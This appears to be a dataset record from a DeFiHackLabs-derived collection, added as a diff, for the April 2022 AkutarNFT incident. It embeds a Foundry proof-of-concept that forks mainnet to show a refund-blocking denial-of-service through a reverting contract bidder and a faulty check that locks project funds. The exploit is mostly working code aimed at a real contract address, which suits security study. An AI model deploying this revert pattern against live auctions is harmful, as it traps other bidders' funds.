@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20220401_akutarnft",
+  "slug": "akutarnft_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "AkutarNFT",
+  "attack_date": "2022-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "AkutarNFT - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n/*\nAkutar NFT Denial of Service(DoS) Exploit PoC\n\nThere are two serious logic vulnerabilities\n\n1. First can cause a DoS attack due to the missing check if the bidder is a contract. As a result, the attacker can call the revert() and stop the honest bidders from getting back their bid amount.\n\n2. The Second will make the project fund (more than 34M USD) being locked forever due to incorrect check in the require statement.\n\nforge test --contracts ./src/test/AkutarNFT_exp.sol -vv  \n*/\ncontract AkutarNFTExploit is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    IAkutarNFT akutarNft = IAkutarNFT(0xF42c318dbfBaab0EEE040279C6a2588Fa01a961d);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 14_636_844); // fork mainnet at 14636844\n    }\n\n    function testDOSAttack() public {\n        address honestUser = 0xca2eB45533a6D5E2657382B0d6Ec01E33a425BF4;\n        address maliciousUser = address(this); // malicious User is a contract address\n\n        cheats.prank(maliciousUser); //maliciousUser makes a bid\n        akutarNft.bid{value: 3.5 ether}(1);\n        console.log(\"honestUser Balance before Bid: \", honestUser.balance / 1 ether);\n\n        cheats.prank(honestUser); //honestUser makes a bid\n        akutarNft.bid{value: 3.75 ether}(1);\n        console.log(\"honestUser Balance after Bid: \", honestUser.balance / 1 ether);\n\n        //Set the block.height to the time when the auction was over and processRefunds() can be invoked\n        //https://etherscan.io/tx/0x62d280abc60f8b604175ab24896c989e6092e496ac01f2f5399b2a62e9feaacf\n        //use - https://www.epochconverter.com/ for UTC <-> epoch\n        cheats.warp(1_650_674_809);\n\n        cheats.prank(maliciousUser);\n        try akutarNft.processRefunds() {}\n        catch Error(string memory Exception) {\n            console.log(\"processRefunds() REVERT : \", Exception);\n        }\n        //Since the honestUser's bid was after maliciousUser's bid, the bid amount of the honestUser is never returned due to the revert Exception\n        console.log(\"honestUser Balance post processRefunds: \", honestUser.balance / 1 ether);\n    }\n\n    function testclaimProjectFunds() public {\n        address ownerOfAkutarNFT = 0xCc0eCD808Ce4fEd81f0552b3889656B28aa2BAe9;\n\n        //Set the block.height to the time when the auction was over and claimProjectFunds() can be invoked\n        cheats.warp(1_650_672_435);\n\n        cheats.prank(ownerOfAkutarNFT);\n        try akutarNft.claimProjectFunds() {}\n        catch Error(string memory Exception) {\n            console.log(\"claimProjectFunds() ERROR : \", Exception);\n        }\n    }\n\n    fallback() external {\n        revert(\"CAUSE REVERT !!!\");\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2022-04/AkutarNFT_exp.sol",
+    "is_unlisted": true
+  }
+}
